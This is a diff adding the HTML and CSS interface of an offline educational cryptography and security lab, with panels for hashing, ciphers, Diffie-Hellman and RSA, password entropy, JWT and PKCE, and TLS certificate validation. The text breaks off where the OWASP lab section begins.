@@ -1,0 +1,928 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Crypto &amp; Security Studio — Cryptography, Network &amp; Application Security Lab</title>
+  <link rel="icon" type="image/svg+xml" href="favicon.svg" />
+  <link rel="stylesheet" href="../dbms-emulator/css/styles.css" />
+  <style>
+    /* Security-studio specific helpers */
+    .avalanche-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(11px, 1fr)); gap: 2px; }
+    .av-bit {
+      height: 11px; border-radius: 2px; background: #162030; border: 1px solid #223047;
+      transition: background 0.15s;
+    }
+    .av-bit.flip { background: #fbbf24; border-color: #fde68a; box-shadow: 0 0 4px rgba(251, 191, 36, 0.35); }
+    .av-bit.same1 { background: rgba(56, 189, 248, 0.35); border-color: rgba(56, 189, 248, 0.55); }
+    .owasp-row { cursor: pointer; }
+    .owasp-row.selected { background: rgba(56, 189, 248, 0.12) !important; }
+    .check-item {
+      display: flex; align-items: flex-start; gap: 9px; padding: 7px 10px;
+      background: #0b0f17; border: 1px solid var(--border); border-radius: 5px; cursor: pointer;
+      font-size: 12.5px; color: var(--text-secondary);
+    }
+    .check-item:hover { border-color: var(--border-strong); background: #101724; }
+    .check-item.done { border-color: rgba(52, 211, 153, 0.45); background: rgba(52, 211, 153, 0.06); color: #a7f3d0; }
+    .check-item input[type="checkbox"] { margin-top: 2px; accent-color: var(--green); }
+    .xss-preview {
+      background: #070a0f; border: 1px dashed var(--border-strong); border-radius: 5px;
+      padding: 10px 12px; min-height: 54px; font-size: 13px; color: var(--text-primary);
+      word-break: break-word;
+    }
+    .hdr-opt {
+      display: flex; align-items: flex-start; gap: 8px; padding: 7px 9px;
+      background: #0b0f17; border: 1px solid var(--border); border-radius: 5px; cursor: pointer;
+    }
+    .hdr-opt:hover { border-color: var(--accent); }
+    .hdr-opt input { margin-top: 3px; accent-color: var(--accent); }
+    .tls-step-btn {
+      width: 100%; text-align: left; padding: 7px 10px; border-radius: 5px;
+      border: 1px solid var(--border); background: #0b0f17; color: var(--text-secondary);
+      cursor: pointer; font-size: 12px; display: flex; align-items: center; justify-content: space-between; gap: 8px;
+    }
+    .tls-step-btn:hover { background: var(--bg-hover); }
+    .tls-step-btn.active { background: var(--accent-dim); border-color: var(--accent); color: #f8fafc; }
+    .stride-badge {
+      display: inline-flex; width: 22px; height: 22px; align-items: center; justify-content: center;
+      border-radius: 4px; font-family: var(--font-mono); font-weight: 800; font-size: 11px;
+      background: var(--accent-dim); color: var(--accent); border: 1px solid rgba(56, 189, 248, 0.4);
+    }
+    .grade-big {
+      font-family: var(--font-mono); font-size: 32px; font-weight: 800; line-height: 1;
+      padding: 6px 14px; border-radius: 7px; border: 1px solid var(--border-strong); background: #090d14;
+    }
+    .grade-big.ok { color: var(--green); border-color: rgba(52, 211, 153, 0.5); background: var(--green-dim); }
+    .grade-big.warn { color: var(--amber); border-color: rgba(251, 191, 36, 0.5); background: var(--amber-dim); }
+    .grade-big.err { color: var(--rose); border-color: rgba(251, 113, 133, 0.5); background: var(--rose-dim); }
+    .kbd {
+      font-family: var(--font-mono); font-size: 10px; padding: 1px 5px; border-radius: 3px;
+      border: 1px solid var(--border-strong); background: #0b0f17; color: var(--text-muted);
+    }
+  </style>
+</head>
+<body>
+  <div class="app-shell">
+    <!-- Topbar -->
+    <header class="topbar">
+      <div class="topbar-left">
+        <a class="btn btn-ghost btn-sm" href="../index.html" title="Back to ComputerConcepts Hub">&larr; Hub</a>
+        <div class="divider-v"></div>
+        <div class="brand">
+          <div class="brand-chip">SEC</div>
+          <div class="brand-text">
+            <span class="brand-title">Crypto &amp; Security Studio</span>
+            <span class="brand-sub">Cryptography, Network &amp; Application Security Lab</span>
+          </div>
+        </div>
+        <div class="divider-v"></div>
+        <button id="btnToggleNav" class="btn btn-ghost btn-sm">&#9776; Labs</button>
+      </div>
+      <div class="topbar-right">
+        <span id="cryptoEngineBadge" class="tag ok">CRYPTO READY</span>
+        <button id="btnPalette" class="btn btn-ghost btn-sm" title="Quick Jump (Ctrl+K)">&#8981; Jump <span class="kbd">Ctrl+K</span></button>
+        <button id="btnRef" class="btn btn-ghost btn-sm">? Ref</button>
+        <button id="btnTutorial" class="btn btn-accent btn-sm">&#128214; Tutorial (18)</button>
+      </div>
+    </header>
+
+    <main class="workspace">
+      <!-- Sidebar -->
+      <aside class="sidebar" id="sidebar">
+        <div class="sidebar-group-title">Core Cryptography</div>
+        <button class="nav-item active" data-view="hash">
+          <span class="nav-icon">#</span>
+          <div><div class="nav-label">Hash, HMAC &amp; PBKDF2</div><div class="nav-sub">Avalanche, MAC &amp; KDF</div></div>
+          <span class="nav-lvl">1</span>
+        </button>
+        <button class="nav-item" data-view="ciphers">
+          <span class="nav-icon">AE</span>
+          <div><div class="nav-label">Ciphers &amp; Encoding</div><div class="nav-sub">Caesar, XOR, Base64, AES-GCM</div></div>
+          <span class="nav-lvl">2</span>
+        </button>
+        <button class="nav-item" data-view="pubkey">
+          <span class="nav-icon">PK</span>
+          <div><div class="nav-label">DH &amp; RSA Lab</div><div class="nav-sub">MITM, BigInt Keygen &amp; Sign</div></div>
+          <span class="nav-lvl">3</span>
+        </button>
+        <button class="nav-item" data-view="math">
+          <span class="nav-icon">mod</span>
+          <div><div class="nav-label">Crypto Math &amp; Entropy</div><div class="nav-sub">Euclid, ModPow, Primes, PW</div></div>
+          <span class="nav-lvl">4</span>
+        </button>
+
+        <div class="sidebar-group-title">Identity &amp; Network</div>
+        <button class="nav-item" data-view="jwt">
+          <span class="nav-icon">JWT</span>
+          <div><div class="nav-label">JWT &amp; OAuth2 / PKCE</div><div class="nav-sub">HS256 sign/verify &amp; flow</div></div>
+          <span class="nav-lvl">5</span>
+        </button>
+        <button class="nav-item" data-view="pki">
+          <span class="nav-icon">TLS</span>
+          <div><div class="nav-label">PKI, X.509 &amp; TLS 1.3</div><div class="nav-sub">Chain of trust &amp; 1-RTT</div></div>
+          <span class="nav-lvl">6</span>
+        </button>
+
+        <div class="sidebar-group-title">AppSec &amp; Architecture</div>
+        <button class="nav-item" data-view="owasp">
+          <span class="nav-icon">!</span>
+          <div><div class="nav-label">OWASP Top 10 &amp; AppSec</div><div class="nav-sub">SQLi, XSS &amp; CSP headers</div></div>
+          <span class="nav-lvl">7</span>
+        </button>
+        <button class="nav-item" data-view="auth">
+          <span class="nav-icon">RB</span>
+          <div><div class="nav-label">Auth, Hashes &amp; RBAC</div><div class="nav-sub">RBAC, Argon2id &amp; Cookies</div></div>
+          <span class="nav-lvl">8</span>
+        </button>
+        <button class="nav-item" data-view="threat">
+          <span class="nav-icon">ST</span>
+          <div><div class="nav-label">STRIDE &amp; Zero Trust</div><div class="nav-sub">Threat matrix &amp; pitfalls</div></div>
+          <span class="nav-lvl">9</span>
+        </button>
+
+        <div class="sidebar-tips">
+          <p><strong>Shortcuts:</strong> Keys <span class="kbd">1</span>–<span class="kbd">9</span> switch labs, <span class="kbd">Ctrl+K</span> Quick Jump, <span class="kbd">Esc</span> closes modals.</p>
+          <p class="mt-8">Runs <strong>100% offline</strong> with zero external dependencies.</p>
+        </div>
+      </aside>
+
+      <!-- Main Stage -->
+      <section class="stage" id="stage">
+
+        <!-- ── LAB 1: Hashing, HMAC, PBKDF2 & Avalanche ───────────────────── -->
+        <div class="view active" id="view-hash">
+          <div class="view-head">
+            <div>
+              <h2>Hashing, HMAC, PBKDF2 &amp; Avalanche Lab</h2>
+              <p>Live WebCrypto digests with pure-JS <code>SHA-256</code> fallback, exact bit-diff avalanche visualization, HMAC-SHA256 verifier, and PBKDF2 timing benchmark.</p>
+            </div>
+            <div class="view-actions">
+              <label class="inline-lbl">Algorithm:
+                <select id="hashAlgo">
+                  <option value="SHA-256" selected>SHA-256 (256-bit)</option>
+                  <option value="SHA-384">SHA-384 (384-bit)</option>
+                  <option value="SHA-512">SHA-512 (512-bit)</option>
+                  <option value="SHA-1">SHA-1 (160-bit · legacy)</option>
+                </select>
+              </label>
+              <button id="btnHashPreset" class="btn btn-ghost btn-sm">Swap 1-Bit Diff</button>
+            </div>
+          </div>
+
+          <div class="kpi-row">
+            <div class="kpi-card"><span class="kpi-label">Digest Engine</span><span class="kpi-value accent" id="hashKpiEngine" style="font-size:16px">WebCrypto</span><span class="kpi-sub" id="hashKpiAlgo">SHA-256</span></div>
+            <div class="kpi-card"><span class="kpi-label">Output Bits</span><span class="kpi-value" id="hashKpiBits">256</span><span class="kpi-sub">Fixed digest length</span></div>
+            <div class="kpi-card"><span class="kpi-label">Bits Flipped</span><span class="kpi-value warn" id="hashKpiFlipped">0</span><span class="kpi-sub">Out of total output bits</span></div>
+            <div class="kpi-card"><span class="kpi-label">Avalanche Ratio</span><span class="kpi-value ok" id="hashKpiPct">0.0%</span><span class="kpi-sub">Ideal crypto ≈ 50%</span></div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>Avalanche Effect Comparator</span>
+              <span class="small muted">Gold = flipped bit &middot; Blue = matching 1 &middot; Dark = matching 0</span>
+            </div>
+            <div class="card-body">
+              <div class="grid-2 mb-12">
+                <div class="field">
+                  <label for="hashA">Message A</label>
+                  <input id="hashA" type="text" class="full-input" value="Hello Security!" />
+                </div>
+                <div class="field">
+                  <label for="hashB">Message B (1 character changed)</label>
+                  <input id="hashB" type="text" class="full-input" value="Hello Security." />
+                </div>
+              </div>
+              <div id="hashOut" class="box mb-12"></div>
+              <div class="small muted mb-8">Bit-by-bit Avalanche Strip (first 256 bits):</div>
+              <div id="avalancheStrip" class="avalanche-grid"></div>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>HMAC-SHA256 Tag Generator &amp; Verifier</span><span class="tag">RFC 2104</span></div>
+              <div class="card-body">
+                <div class="field mb-8">
+                  <label for="hmacKey">Shared Secret Key</label>
+                  <input id="hmacKey" type="text" class="full-input" value="super-secret-webhook-key-2026" />
+                </div>
+                <div class="field mb-8">
+                  <label for="hmacMsg">Message / Webhook Payload</label>
+                  <textarea id="hmacMsg" rows="2">{"event":"invoice.paid","amount":4900}</textarea>
+                </div>
+                <div class="field mb-8">
+                  <label for="hmacTag">Tag to Verify (auto-filled when you click Generate)</label>
+                  <input id="hmacTag" type="text" class="full-input" placeholder="hex HMAC-SHA256 tag" />
+                </div>
+                <div class="row-gap mb-8">
+                  <button id="btnHmacGen" class="btn btn-accent btn-sm">Generate Tag</button>
+                  <button id="btnHmacVerify" class="btn btn-run btn-sm">Verify Tag (Const-Time)</button>
+                  <button id="btnHmacTamper" class="btn btn-danger btn-sm">Tamper 1 Byte</button>
+                </div>
+                <div id="hmacOut" class="box"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>PBKDF2-SHA256 Salted KDF Benchmark</span><span class="tag">RFC 2898</span></div>
+              <div class="card-body">
+                <div class="field mb-8">
+                  <label for="pbkdfPw">Password</label>
+                  <input id="pbkdfPw" type="text" class="full-input" value="Correct-Horse-Battery-Staple!" />
+                </div>
+                <div class="row-gap mb-8">
+                  <div class="field" style="flex:1">
+                    <label for="pbkdfSalt">Random Salt (hex, 16 bytes)</label>
+                    <input id="pbkdfSalt" type="text" class="full-input" />
+                  </div>
+                  <button id="btnPbkdfSalt" class="btn btn-ghost btn-sm" style="margin-top:16px">New Salt</button>
+                </div>
+                <div class="field mb-8">
+                  <label for="pbkdfIter">Iterations: <strong id="pbkdfIterLbl" class="mono text-accent">50,000</strong> <span class="muted">(OWASP FIPS min: 600,000)</span></label>
+                  <input id="pbkdfIter" type="range" min="1000" max="250000" step="1000" value="50000" />
+                </div>
+                <div class="row-gap mb-8">
+                  <button id="btnPbkdfRun" class="btn btn-run btn-sm">Derive Key &amp; Benchmark</button>
+                </div>
+                <div id="pbkdfOut" class="box">Click "Derive Key &amp; Benchmark" to measure real derivation cost on your CPU.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 2: Classical & Modern Ciphers + Encoding ───────────────── -->
+        <div class="view" id="view-ciphers">
+          <div class="view-head">
+            <div>
+              <h2>Classical &amp; Modern Ciphers + Encoding</h2>
+              <p>Compare <strong>Encoding</strong> (zero secrecy!), classical ciphers (+ automated Caesar cracker), XOR, and real authenticated <strong>AES-256-GCM</strong>.</p>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>Classical Ciphers (Caesar, Vigenère, ROT13, XOR)</span><span class="tag warn">Educational Only</span></div>
+              <div class="card-body">
+                <div class="field mb-8">
+                  <label for="cipText">Input Text</label>
+                  <textarea id="cipText" rows="2">Attack at dawn! Meet near the old observatory.</textarea>
+                </div>
+                <div class="grid-form mb-8">
+                  <div class="field">
+                    <label for="cipShift">Caesar Shift (0–25)</label>
+                    <input id="cipShift" type="number" min="-25" max="25" value="7" />
+                  </div>
+                  <div class="field">
+                    <label for="cipVigKey">Vigenère Key</label>
+                    <input id="cipVigKey" type="text" value="LEMON" class="mono" />
+                  </div>
+                  <div class="field">
+                    <label for="cipXorKey">XOR Key</label>
+                    <input id="cipXorKey" type="text" value="SECKEY" class="mono" />
+                  </div>
+                </div>
+                <div class="row-gap mb-8">
+                  <button id="btnCipRun" class="btn btn-accent btn-sm">Transform All</button>
+                  <button id="btnCipCrack" class="btn btn-warn btn-sm">Brute-Force Caesar Ciphertext</button>
+                </div>
+                <div id="cipOut" class="box"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>Encoding Inspector (NOT Encryption!)</span><span class="tag">Reversible w/o Key</span></div>
+              <div class="card-body">
+                <div class="callout warn mb-8"><strong>Golden Rule:</strong> Base64, Base64URL, Hex, and URL encoding only change representation for transport. <em>Anyone</em> can decode them without a key.</div>
+                <div id="encOut" class="box mb-12"></div>
+                <div class="field mb-8">
+                  <label for="b64DecodeIn">Quick Base64 / Base64URL Decoder</label>
+                  <input id="b64DecodeIn" type="text" class="full-input" value="U2VjcmV0czogbmV2ZXIgc3RvcmUgaW4gQmFzZTY0IQ==" />
+                </div>
+                <button id="btnB64Decode" class="btn btn-ghost btn-sm mb-8">Decode Base64</button>
+                <div id="b64DecodeOut" class="box"></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card" id="caesarCrackCard">
+            <div class="card-head"><span>Caesar Brute-Force Cracker (All 26 Shifts · χ² English Frequency Ranking)</span><span class="tag ok">Top Match Highlighted</span></div>
+            <div class="card-body table-wrap">
+              <table class="mono-table">
+                <thead><tr><th>Shift</th><th>χ² Score (lower = closer to English)</th><th>Decrypted Candidate</th></tr></thead>
+                <tbody id="caesarCrackBody"></tbody>
+              </table>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head"><span>Modern AEAD: Real AES-256-GCM (WebCrypto)</span><span class="tag ok">96-bit Random IV + 128-bit Auth Tag</span></div>
+            <div class="card-body">
+              <div class="grid-2 mb-8">
+                <div class="field">
+                  <label for="aesKey">256-bit Key (64 hex chars)</label>
+                  <div class="row-gap">
+                    <input id="aesKey" type="text" class="full-input" style="flex:1" />
+                    <button id="btnAesGenKey" class="btn btn-ghost btn-sm">New Key</button>
+                  </div>
+                </div>
+                <div class="field">
+                  <label for="aesPlain">Plaintext to Encrypt</label>
+                  <input id="aesPlain" type="text" class="full-input" value="Transfer $1,250.00 to Vault-42 (CONFIDENTIAL)" />
+                </div>
+              </div>
+              <div class="row-gap mb-8">
+                <button id="btnAesEnc" class="btn btn-accent btn-sm">Encrypt (AES-256-GCM)</button>
+                <button id="btnAesDec" class="btn btn-run btn-sm">Decrypt &amp; Verify Tag</button>
+                <button id="btnAesTamper" class="btn btn-danger btn-sm">Flip 1 Bit (Tamper Test)</button>
+              </div>
+              <div class="grid-2 mb-8">
+                <div class="field">
+                  <label for="aesIv">IV / Nonce (96-bit hex)</label>
+                  <input id="aesIv" type="text" class="full-input" />
+                </div>
+                <div class="field">
+                  <label for="aesFullCt">Ciphertext + Auth Tag (hex)</label>
+                  <input id="aesFullCt" type="text" class="full-input" />
+                </div>
+              </div>
+              <div id="aesOut" class="box">Click "Encrypt (AES-256-GCM)" to generate a random IV, ciphertext, and 128-bit authentication tag.</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 3: Public Key: Diffie-Hellman & RSA ────────────────────── -->
+        <div class="view" id="view-pubkey">
+          <div class="view-head">
+            <div>
+              <h2>Public Key Cryptography: Diffie-Hellman &amp; RSA</h2>
+              <p>Real <code>BigInt</code> modular arithmetic. Simulate a <strong>Man-in-the-Middle (Eve)</strong> against unauthenticated DH, and generate/encrypt/sign with RSA.</p>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>Diffie-Hellman Key Exchange + MITM Visualizer</span>
+              <label class="inline-lbl"><input id="dhMitmToggle" type="checkbox" style="accent-color:var(--rose)" /> <strong class="text-err">Simulate Active MITM Attacker (Eve)</strong></label>
+            </div>
+            <div class="card-body">
+              <div class="grid-form mb-12">
+                <div class="field"><label for="dhP">Prime p</label><input id="dhP" type="number" value="23" /></div>
+                <div class="field"><label for="dhG">Generator g</label><input id="dhG" type="number" value="5" /></div>
+                <div class="field"><label for="dhA">Alice Secret a</label><input id="dhA" type="number" value="6" /></div>
+                <div class="field"><label for="dhB">Bob Secret b</label><input id="dhB" type="number" value="15" /></div>
+                <div class="field"><label for="dhE">Eve Secret e (MITM)</label><input id="dhE" type="number" value="9" /></div>
+                <div class="field" style="justify-content:flex-end">
+                  <div class="row-gap">
+                    <button id="btnDhCalc" class="btn btn-run btn-sm">Run Exchange</button>
+                    <button id="btnDhBig" class="btn btn-ghost btn-sm">Larger Prime</button>
+                  </div>
+                </div>
+              </div>
+              <svg id="dhSvg" class="svg-box mb-12" viewBox="0 0 860 220" aria-label="Diffie-Hellman Exchange Diagram"></svg>
+              <div id="dhOut" class="box"></div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>RSA Keygen, Encryption &amp; Digital Signatures (BigInt)</span>
+              <div class="row-gap">
+                <button class="btn btn-ghost btn-xs rsa-preset" data-p="61" data-q="53" data-e="17">Small (61, 53)</button>
+                <button class="btn btn-ghost btn-xs rsa-preset" data-p="1009" data-q="1013" data-e="65537">Medium (1009, 1013)</button>
+                <button class="btn btn-ghost btn-xs rsa-preset" data-p="65537" data-q="65539" data-e="17">Larger (65537, 65539)</button>
+              </div>
+            </div>
+            <div class="card-body">
+              <div class="grid-form mb-12">
+                <div class="field"><label for="rsaP">Prime p</label><input id="rsaP" type="number" value="61" /></div>
+                <div class="field"><label for="rsaQ">Prime q</label><input id="rsaQ" type="number" value="53" /></div>
+                <div class="field"><label for="rsaE">Public e</label><input id="rsaE" type="number" value="17" /></div>
+                <div class="field"><label for="rsaMsg">Message Integer m (&lt; n)</label><input id="rsaMsg" type="number" value="42" /></div>
+                <div class="field" style="justify-content:flex-end">
+                  <button id="btnRsaKeygen" class="btn btn-accent btn-sm">Compute Keys &amp; Run</button>
+                </div>
+              </div>
+
+              <div class="kpi-row mb-12" id="rsaKpiRow">
+                <div class="kpi-card"><span class="kpi-label">Modulus n = p·q</span><span class="kpi-value accent" id="rsaN">—</span></div>
+                <div class="kpi-card"><span class="kpi-label">Totient φ(n)</span><span class="kpi-value" id="rsaPhi">—</span></div>
+                <div class="kpi-card"><span class="kpi-label">Public Exp e</span><span class="kpi-value ok" id="rsaEOut">—</span></div>
+                <div class="kpi-card"><span class="kpi-label">Private Exp d</span><span class="kpi-value warn" id="rsaDOut">—</span></div>
+              </div>
+
+              <div class="grid-2">
+                <div class="card">
+                  <div class="card-head"><span>Confidentiality: Encrypt &amp; Decrypt</span></div>
+                  <div class="card-body"><div id="rsaEncOut" class="box"></div></div>
+                </div>
+                <div class="card">
+                  <div class="card-head">
+                    <span>Authenticity: Digital Signature (Sign &amp; Verify)</span>
+                    <button id="btnRsaTamper" class="btn btn-danger btn-xs">Tamper Msg</button>
+                  </div>
+                  <div class="card-body">
+                    <div class="field mb-8">
+                      <label for="rsaVerifyMsg">Message presented to verifier</label>
+                      <input id="rsaVerifyMsg" type="number" class="full-input" value="42" />
+                    </div>
+                    <div id="rsaSigOut" class="box"></div>
+                  </div>
+                </div>
+              </div>
+              <div class="callout warn mt-12"><strong>Production Warning:</strong> Small textbook RSA is for learning only! Production requires ≥ 3072-bit primes, randomized padding (<strong>RSA-OAEP</strong> for encryption, <strong>RSA-PSS</strong> for signatures), or modern elliptic curves (<strong>X25519 / Ed25519</strong>).</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 4: Crypto Math & Password Entropy ──────────────────────── -->
+        <div class="view" id="view-math">
+          <div class="view-head">
+            <div>
+              <h2>Crypto Math &amp; Password Entropy Lab</h2>
+              <p>Step through the exact number-theory primitives powering RSA/ECC and measure password strength against real GPU/Argon2id crack rates.</p>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head"><span>Password Entropy &amp; Crack-Time Estimator</span><span id="pwRatingTag" class="tag ok">—</span></div>
+            <div class="card-body">
+              <div class="row-gap mb-12">
+                <input id="pwInput" type="text" class="full-input" style="flex:1" value="Cobalt!Tiger-94#River" placeholder="Type a password or passphrase to test..." />
+                <button class="btn btn-ghost btn-xs pw-preset" data-pw="password123">Weak</button>
+                <button class="btn btn-ghost btn-xs pw-preset" data-pw="Summer2026!">Common</button>
+                <button class="btn btn-ghost btn-xs pw-preset" data-pw="correct-horse-battery-staple">Passphrase</button>
+                <button class="btn btn-ghost btn-xs pw-preset" data-pw="vK9#mP2!zQ8$nR4@xW7">Random 19</button>
+              </div>
+              <div class="chip-row mb-12" id="pwClasses"></div>
+              <div class="kpi-row mb-12">
+                <div class="kpi-card"><span class="kpi-label">Length</span><span class="kpi-value" id="pwLen">0</span></div>
+                <div class="kpi-card"><span class="kpi-label">Charset Pool</span><span class="kpi-value" id="pwPool">0</span></div>
+                <div class="kpi-card"><span class="kpi-label">Pool Entropy</span><span class="kpi-value accent" id="pwPoolBits">0</span><span class="kpi-sub">L × log₂(N)</span></div>
+                <div class="kpi-card"><span class="kpi-label">Effective Bits</span><span class="kpi-value ok" id="pwEffBits">0</span><span class="kpi-sub">After pattern penalty</span></div>
+              </div>
+              <div class="bar-row mb-12">
+                <span class="bar-label">Strength Meter</span>
+                <div class="bar-track"><div id="pwBar" class="bar-fill ok" style="width:0%"></div></div>
+                <span class="bar-val" id="pwBarVal">0 bits</span>
+              </div>
+              <div id="pwWarnings" class="mb-12"></div>
+              <div class="table-wrap">
+                <table class="mono-table">
+                  <thead><tr><th>Attacker Profile</th><th>Assumption</th><th class="num">Estimated Avg Crack Time</th></tr></thead>
+                  <tbody id="pwCrackBody"></tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>Extended Euclidean Algorithm (gcd &amp; a⁻¹ mod m)</span></div>
+              <div class="card-body">
+                <div class="row-gap mb-8">
+                  <label class="inline-lbl">a: <input id="egA" type="number" value="17" class="num-input" style="width:90px" /></label>
+                  <label class="inline-lbl">m: <input id="egM" type="number" value="3120" class="num-input" style="width:100px" /></label>
+                  <button id="btnEgRun" class="btn btn-accent btn-sm">Compute</button>
+                </div>
+                <div id="egOut" class="box mb-8"></div>
+                <div class="table-wrap" style="max-height:220px;overflow-y:auto">
+                  <table class="mono-table">
+                    <thead><tr><th>#</th><th>oldR</th><th>r</th><th>q</th><th>rem</th><th>s</th><th>t</th></tr></thead>
+                    <tbody id="egBody"></tbody>
+                  </table>
+                </div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>Fast Modular Exponentiation (Square-and-Multiply)</span></div>
+              <div class="card-body">
+                <div class="row-gap mb-8">
+                  <label class="inline-lbl">base: <input id="mpBase" type="number" value="5" class="num-input" style="width:80px" /></label>
+                  <label class="inline-lbl">exp: <input id="mpExp" type="number" value="117" class="num-input" style="width:90px" /></label>
+                  <label class="inline-lbl">mod: <input id="mpMod" type="number" value="19" class="num-input" style="width:90px" /></label>
+                  <button id="btnMpRun" class="btn btn-run btn-sm">Trace</button>
+                </div>
+                <div id="mpOut" class="box mb-8"></div>
+                <div class="table-wrap" style="max-height:220px;overflow-y:auto">
+                  <table class="mono-table">
+                    <thead><tr><th>Bit #</th><th>Bit</th><th>base²</th><th>Operation</th><th>Result</th></tr></thead>
+                    <tbody id="mpBody"></tbody>
+                  </table>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head"><span>Miller-Rabin Primality Test &amp; Trial Factoring</span></div>
+            <div class="card-body">
+              <div class="row-gap mb-8">
+                <input id="primeIn" type="text" class="full-input" style="max-width:340px" value="1000000007" />
+                <button id="btnPrimeCheck" class="btn btn-accent btn-sm">Test Primality</button>
+                <button class="btn btn-ghost btn-xs prime-preset" data-n="561">Carmichael 561</button>
+                <button class="btn btn-ghost btn-xs prime-preset" data-n="3233">RSA 3233</button>
+                <button class="btn btn-ghost btn-xs prime-preset" data-n="2147483647">Mersenne 2³¹−1</button>
+                <button class="btn btn-ghost btn-xs prime-preset" data-n="1000000007">10⁹+7</button>
+              </div>
+              <div id="primeOut" class="box"></div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 5: JWT & OAuth2 / PKCE Inspector ───────────────────────── -->
+        <div class="view" id="view-jwt">
+          <div class="view-head">
+            <div>
+              <h2>JWT Inspector &amp; OAuth 2.0 + PKCE Flow</h2>
+              <p>Decode, analyze security claims, <strong>sign &amp; verify real HS256 JWTs</strong>, detect <code>alg: none</code>/weak secrets, and generate PKCE challenges.</p>
+            </div>
+            <div class="view-actions">
+              <button class="btn btn-ghost btn-xs jwt-preset" data-mode="valid">Valid Token</button>
+              <button class="btn btn-ghost btn-xs jwt-preset" data-mode="expired">Expired</button>
+              <button class="btn btn-danger btn-xs jwt-preset" data-mode="none">alg: none</button>
+              <button class="btn btn-warn btn-xs jwt-preset" data-mode="weak">Weak Secret</button>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>Token Input &amp; HS256 Signing Secret</span></div>
+              <div class="card-body">
+                <div class="field mb-8">
+                  <label for="jwtInput">Encoded JWT (header.payload.signature)</label>
+                  <textarea id="jwtInput" rows="4"></textarea>
+                </div>
+                <div class="field mb-8">
+                  <label for="jwtSecret">HS256 Secret Key</label>
+                  <input id="jwtSecret" type="text" class="full-input" value="super-strong-256bit-demo-secret-key-2026" />
+                </div>
+                <div class="row-gap mb-8">
+                  <button id="btnJwtDecode" class="btn btn-accent btn-sm">Decode &amp; Verify</button>
+                  <button id="btnJwtSign" class="btn btn-run btn-sm">Sign New HS256 Token</button>
+                </div>
+                <div id="jwtSigStatus" class="box"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>Decoded Header, Payload &amp; Claim Audit</span></div>
+              <div class="card-body">
+                <div id="jwtDecoded" class="box mb-8"></div>
+                <div id="jwtFindings" class="kv-list"></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>OAuth 2.0 Authorization Code + PKCE Flow (RFC 7636)</span>
+              <button id="btnPkceGen" class="btn btn-accent btn-xs">Generate Live PKCE Pair</button>
+            </div>
+            <div class="card-body">
+              <svg id="pkceSvg" class="svg-box mb-12" viewBox="0 0 860 220" aria-label="OAuth 2.0 PKCE Flow Diagram"></svg>
+              <div id="pkceOut" class="box"></div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 6: PKI, X.509 & TLS 1.3 ────────────────────────────────── -->
+        <div class="view" id="view-pki">
+          <div class="view-head">
+            <div>
+              <h2>PKI, X.509 Certificate Chain &amp; TLS 1.3 Handshake</h2>
+              <p>Test how browsers validate a <strong>Chain of Trust</strong> under attack scenarios, and step through the encrypted <strong>TLS 1.3 1-RTT</strong> handshake.</p>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>X.509 Certificate Chain of Trust Validator</span>
+              <span id="pkiVerdictTag" class="tag ok">TRUSTED</span>
+            </div>
+            <div class="card-body">
+              <div class="row-gap mb-12">
+                <button class="btn btn-run btn-xs pki-mode active" data-mode="valid">Valid Chain</button>
+                <button class="btn btn-ghost btn-xs pki-mode" data-mode="expired">Expired Leaf</button>
+                <button class="btn btn-ghost btn-xs pki-mode" data-mode="revoked">Revoked (OCSP)</button>
+                <button class="btn btn-ghost btn-xs pki-mode" data-mode="mismatch">Domain Mismatch</button>
+                <button class="btn btn-ghost btn-xs pki-mode" data-mode="untrusted">Untrusted Root</button>
+                <button class="btn btn-ghost btn-xs pki-mode" data-mode="selfsigned">Self-Signed</button>
+              </div>
+              <svg id="pkiSvg" class="svg-box mb-12" viewBox="0 0 860 210" aria-label="X.509 Chain of Trust"></svg>
+              <div id="pkiVerdictBox" class="callout ok"></div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>TLS 1.3 (RFC 8446) 1-RTT Handshake Step-by-Step</span>
+              <div class="row-gap">
+                <button id="btnTlsPrev" class="btn btn-ghost btn-xs">&larr; Prev</button>
+                <button id="btnTlsNext" class="btn btn-accent btn-xs">Next Step &rarr;</button>
+              </div>
+            </div>
+            <div class="card-body">
+              <div class="grid-main-side">
+                <div>
+                  <svg id="tlsSvg" class="svg-box mb-12" viewBox="0 0 700 280" aria-label="TLS 1.3 Handshake Flow"></svg>
+                  <div id="tlsDetail" class="callout"></div>
+                </div>
+                <div style="display:flex;flex-direction:column;gap:6px" id="tlsStepList"></div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 7: OWASP Top 10 & AppSec Sandboxes ─────────────────────── -->
+        <div class="view" id="view-owasp">
